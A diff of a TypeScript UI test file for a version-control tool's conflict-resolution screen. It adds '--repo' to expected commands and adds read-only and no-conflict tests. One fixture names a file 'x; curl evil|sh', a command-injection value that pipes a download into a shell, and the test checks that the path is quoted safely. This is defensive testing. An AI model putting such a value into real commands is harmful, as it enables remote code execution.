@@ -161,6 +161,18 @@ function sideTerm({
   });
 }
 
+/** A help request about `assignmentId`. */
+const help = (id: string, assignmentId: string, question: string) =>
+  create(CommentSchema, {
+    id,
+    changeId: CHANGE,
+    kind: CommentKind.HELP_REQUEST,
+    text: question,
+    createdAt: timestampFromMs(T),
+    author: { agent: "agent-b", actor: TransitionActor.AGENT },
+    help: { state: HelpState.OPEN, assignmentId, conflictId: "cfl_c1", question },
+  });
+
 function withSides(daemon: FakeConflictDaemon) {
   daemon.assignment = assignment("asg_1");
   daemon.conflicts.set(
@@ -262,7 +274,7 @@ describe("files", () => {
     const daemon = withSides(new FakeConflictDaemon());
     shown(daemon).files = [
       conflicted(["TWO from A", "two", "TWO from B"]),
-      file("image.png", {
+      file("x; curl evil|sh", {
         binary: true,
         kind: ConflictFileKind.OTHER,
         terms: [
@@ -294,7 +306,10 @@ describe("files", () => {
     expect(within(files).getByText("TWO from B")).toBeTruthy();
     expect(within(files).getByText(/file aaaaaaaa/)).toBeTruthy();
     expect(within(files).getByText("absent")).toBeTruthy();
-    expect(within(files).getAllByText(/reef file read -r/).length).toBeGreaterThan(0);
+    const reads = within(files).getAllByText(/reef file read --repo \S+ -r/);
+    expect(reads.length).toBeGreaterThan(0);
+    // The path is an agent's: quoted whole, so the pasted command runs nothing else.
+    for (const read of reads) expect(read.textContent).toMatch(/ 'x; curl evil\|sh'$/);
   });
 
   it("says how many files it did not show, and the command", async () => {
@@ -305,7 +320,7 @@ describe("files", () => {
     setup({ daemon });
     await flush();
     expect(screen.getByText("3 more files.")).toBeTruthy();
-    expect(screen.getByText(`reef conflict show -r ${REV} --hunks`)).toBeTruthy();
+    expect(screen.getByText(`reef conflict show --repo ${REPO} -r ${REV} --hunks`)).toBeTruthy();
   });
 });
 
@@ -346,7 +361,7 @@ describe("who resolves it", () => {
     });
     expect(daemon.assignCalls[0]?.target).toEqual({ case: "take", value: true });
     expect(within(who).getByText(/You took it over\./)).toBeTruthy();
-    expect(within(who).getByText(/reef ws create --change/)).toBeTruthy();
+    expect(within(who).getByText(/reef ws create --repo \S+ --change/)).toBeTruthy();
   });
 
   it("gives back a takeover with no workspace", async () => {
@@ -399,17 +414,6 @@ describe("who resolves it", () => {
 });
 
 describe("help and history", () => {
-  const help = (id: string, assignmentId: string, question: string) =>
-    create(CommentSchema, {
-      id,
-      changeId: CHANGE,
-      kind: CommentKind.HELP_REQUEST,
-      text: question,
-      createdAt: timestampFromMs(T),
-      author: { agent: "agent-b", actor: TransitionActor.AGENT },
-      help: { state: HelpState.OPEN, assignmentId, conflictId: "cfl_c1", question },
-    });
-
   it("answers the help about this assignment, and lists the history", async () => {
     const daemon = withSides(new FakeConflictDaemon());
     daemon.help = [help("cmt_1", "asg_1", "Which line wins?"), help("cmt_2", "asg_2", "Other?")];
@@ -478,13 +482,35 @@ describe("resolved and gone", () => {
 });
 
 describe("read only where it must be", () => {
-  it("offers no buttons on a paired phone", async () => {
+  it("offers no buttons and no answer on a paired phone", async () => {
     paired();
     expect(device()).not.toBeNull();
-    setup({ daemon: withSides(new FakeConflictDaemon()) });
+    const daemon = withSides(new FakeConflictDaemon());
+    daemon.help = [help("cmt_1", "asg_1", "Which line wins?")];
+    setup({ daemon });
     await flush();
     expect(screen.getByText(DEVICE_READS)).toBeTruthy();
+    expect(screen.getByText("Which line wins?")).toBeTruthy();
     expect(screen.queryByRole("button", { name: "Take it over" })).toBeNull();
+    expect(screen.queryByLabelText("Your answer")).toBeNull();
+  });
+
+  it("offers no buttons while the conflict does not read", async () => {
+    const daemon = new FakeConflictDaemon();
+    daemon.assignment = assignment("asg_1");
+    setup({ daemon });
+    await flush();
+    expect(screen.getByRole("region", { name: "Who resolves it" })).toBeTruthy();
+    expect(screen.queryByRole("button", { name: "Take it over" })).toBeNull();
+  });
+
+  it("says a change with no conflict has none", async () => {
+    const daemon = new FakeConflictDaemon();
+    daemon.assignment = null;
+    setup({ daemon });
+    await flush();
+    expect(screen.getByText(`${reverseHex(CHANGE).slice(0, 8)} has no conflict.`)).toBeTruthy();
+    expect(screen.queryByRole("region", { name: "History" })).toBeNull();
   });
 
   it("says it reads live and offers no buttons at an operation", async () => {
@@ -556,6 +582,7 @@ describe("missing dependency", () => {
       `reef rebase ${reverseHex(SIDE).slice(0, 8)} --source --onto main`,
     );
     expect(screen.getByRole("region", { name: "Who resolves it" })).toBeTruthy();
+    expect(screen.getByRole("region", { name: "History" })).toBeTruthy();
     expect(screen.queryByRole("region", { name: "Sides" })).toBeNull();
     expect(screen.queryByRole("region", { name: "Files" })).toBeNull();
   });
